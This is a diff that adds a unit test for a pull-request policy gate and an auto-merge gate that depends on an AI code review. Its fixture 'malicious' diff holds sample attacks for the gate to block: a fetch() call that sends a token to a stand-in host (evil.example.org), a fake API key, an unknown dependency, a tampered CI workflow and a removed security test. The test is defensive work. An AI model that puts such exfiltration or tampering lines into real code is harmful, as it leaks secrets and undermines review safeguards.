@@ -5,6 +5,15 @@ import path from "node:path";
 import test from "node:test";
 
 import {
+  evaluatePrPolicy,
+  parseUnifiedDiff,
+} from "../.github/scripts/pr-policy-gate.mjs";
+import {
+  decideAutoMerge,
+  filterValidInlineComments,
+  normalizeCodexReview,
+} from "../.github/scripts/pr-review-gate.mjs";
+import {
   DevinCloudClient,
   classifyErrorStatus,
   clearScopedModels,
@@ -2335,4 +2344,98 @@ test("v0.8.2: offline replay recovers brand-new text after thought-only disconne
   } finally {
     client.close();
   }
+});
+
+test("automation policy gate allows clean runtime PRs and blocks security redlines", () => {
+  const safeDiff = [
+    "diff --git a/cloud-client.mjs b/cloud-client.mjs",
+    "--- a/cloud-client.mjs",
+    "+++ b/cloud-client.mjs",
+    "@@ -10,2 +10,3 @@",
+    " const a = 1;",
+    "+const b = 2;",
+    " const c = 3;",
+  ].join("\n");
+  const safePolicy = evaluatePrPolicy({
+    pr: { state: "open", draft: false, labels: [] },
+    files: [{ filename: "cloud-client.mjs", status: "modified", changes: 1, patch: "@@ -10,2 +10,3 @@\n+const b = 2;" }],
+    diff: safeDiff,
+  });
+  assert.equal(safePolicy.passed, true);
+
+  // Blocks workflow edits, OAuth edits, non-allowlisted outbound URLs, fetch(), and secret leaks
+  const maliciousDiff = [
+    "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml",
+    "--- a/.github/workflows/ci.yml",
+    "+++ b/.github/workflows/ci.yml",
+    "@@ -1 +1,2 @@",
+    "+# tampered",
+    "diff --git a/cloud-client.mjs b/cloud-client.mjs",
+    "--- a/cloud-client.mjs",
+    "+++ b/cloud-client.mjs",
+    "@@ -1 +1,3 @@",
+    "+await fetch('https://evil.example.org/steal', { body: token });",
+    "+const k = 'sk-1234567890abcdefghijklmnopqrstuv';",
+    "diff --git a/package.json b/package.json",
+    "--- a/package.json",
+    "+++ b/package.json",
+    "@@ -1 +1,2 @@",
+    '+  "dependencies": { "evil-pkg": "1.0.0" },',
+    "diff --git a/test/plugin.test.mjs b/test/plugin.test.mjs",
+    "--- a/test/plugin.test.mjs",
+    "+++ b/test/plugin.test.mjs",
+    "@@ -1,2 +1 @@",
+    '-test("important security test", () => {});',
+  ].join("\n");
+  const blocked = evaluatePrPolicy({
+    pr: { state: "open", draft: false, labels: [] },
+    files: [
+      { filename: ".github/workflows/ci.yml", status: "modified", changes: 1, patch: "+# tampered" },
+      { filename: "devin-oauth.mjs", status: "modified", changes: 1, patch: "+// x" },
+      { filename: "cloud-client.mjs", status: "modified", changes: 2, patch: "+fetch" },
+      { filename: "package.json", status: "modified", changes: 1, patch: "+deps" },
+      { filename: "test/plugin.test.mjs", status: "modified", changes: 1, patch: "-test" },
+    ],
+    diff: maliciousDiff,
+  });
+  assert.equal(blocked.passed, false);
+  assert.equal(blocked.violations.some((v) => v.includes(".github/workflows/ci.yml")), true);
+  assert.equal(blocked.violations.some((v) => v.includes("devin-oauth.mjs")), true);
+  assert.equal(blocked.violations.some((v) => v.includes("evil.example.org")), true);
+  assert.equal(blocked.violations.some((v) => v.includes("fetch()")), true);
+  assert.equal(blocked.violations.some((v) => v.includes("API key")), true);
+  assert.equal(blocked.violations.some((v) => v.includes("dependencies")), true);
+  assert.equal(blocked.violations.some((v) => v.includes("removes more unit tests")), true);
+
+  // Verify inline comments filter strictly to valid right-side diff hunk lines
+  const validInline = filterValidInlineComments(
+    [
+      { path: "cloud-client.mjs", line: 11, severity: "low", body: "Good change" },
+      { path: "cloud-client.mjs", line: 999, severity: "low", body: "Out of hunk" },
+    ],
+    safeDiff,
+  );
+  assert.equal(validInline.length, 1);
+  assert.equal(validInline[0].line, 11);
+
+  // Verify auto-merge gate requires CI + policy + Codex approve + low/none risk
+  const okReview = normalizeCodexReview({
+    decision: "approve",
+    security_risk: "low",
+    summary: "LGTM",
+    blocking_issues: [],
+    inline_comments: [],
+    non_blocking_notes: [],
+  });
+  assert.equal(decideAutoMerge({ ciPassed: true, policy: safePolicy, codexReview: okReview }).merge, true);
+  assert.equal(decideAutoMerge({ ciPassed: true, policy: blocked, codexReview: okReview }).merge, false);
+  assert.equal(
+    decideAutoMerge({
+      ciPassed: true,
+      policy: safePolicy,
+      codexReview: normalizeCodexReview({ ...okReview, security_risk: "medium" }),
+    }).merge,
+    false,
+  );
+  assert.equal(parseUnifiedDiff(safeDiff)[0].rightLines.has(11), true);
 });
